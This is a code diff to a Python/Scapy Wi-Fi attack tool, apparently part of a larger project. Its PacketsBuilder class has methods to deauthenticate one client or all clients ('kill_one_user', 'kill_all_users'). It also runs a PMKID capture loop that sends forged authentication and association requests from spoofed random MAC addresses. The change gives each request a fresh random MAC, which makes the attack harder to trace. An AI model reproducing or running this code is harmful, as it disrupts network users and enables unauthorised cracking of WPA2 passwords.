@@ -18,7 +18,6 @@ class PacketsBuilder():
     def __init__(self, bssid : str, device : str, ssid: str):
         self.bssid = bssid
         self.device = device
-        self.random_mac = generate_random_mac()
         self.ssid = ssid 
 
     async def kill_one_user(self, client_mac : str) -> bool:
@@ -44,15 +43,15 @@ class PacketsBuilder():
     async def kill_all_users(self) -> bool:
         return await self.kill_one_user('ff:ff:ff:ff:ff:ff')
 
-    async def auth_request(self):
+    async def auth_request(self, random_mac : str):
         packet = (
             RadioTap() /
-            Dot11(addr1=self.bssid, addr2=self.random_mac, addr3=self.bssid) / 
+            Dot11(addr1=self.bssid, addr2=random_mac, addr3=self.bssid) / 
             Dot11Auth(algo=0, seqnum=1, status=0)
         )
         await asyncio.to_thread(sendp, packet, iface=self.device, count=1, verbose=False)
 
-    async def asso_request(self):
+    async def asso_request(self, random_mac : str):
         rsn_ie_bytes = (
             b"\x01\x00"          # RSN Version (always 1)
             b"\x00\x0f\xac\x02"  # Group Cipher Suite: AES (CCMP)
@@ -65,7 +64,7 @@ class PacketsBuilder():
         )
         packet = (
             RadioTap() /
-                Dot11(addr1=self.bssid, addr2=self.random_mac, addr3=self.bssid) /
+                Dot11(addr1=self.bssid, addr2=random_mac, addr3=self.bssid) /
                 Dot11AssoReq(cap=0x1104, listen_interval=10) /
                 Dot11Elt(ID=0, info=self.ssid.encode()) /
                 Dot11Elt(ID=48, info=rsn_ie_bytes)
@@ -74,10 +73,12 @@ class PacketsBuilder():
 
     async def pmkid_loop(self):
         for _ in range(0, 6):
-            await self.auth_request()
+            random_mac = generate_random_mac()
+
+            await self.auth_request(random_mac)
             await asyncio.sleep(0.1)
 
-            await self.asso_request()
+            await self.asso_request(random_mac)
             await asyncio.sleep(4)
 
         print("pmkid loop was ended")
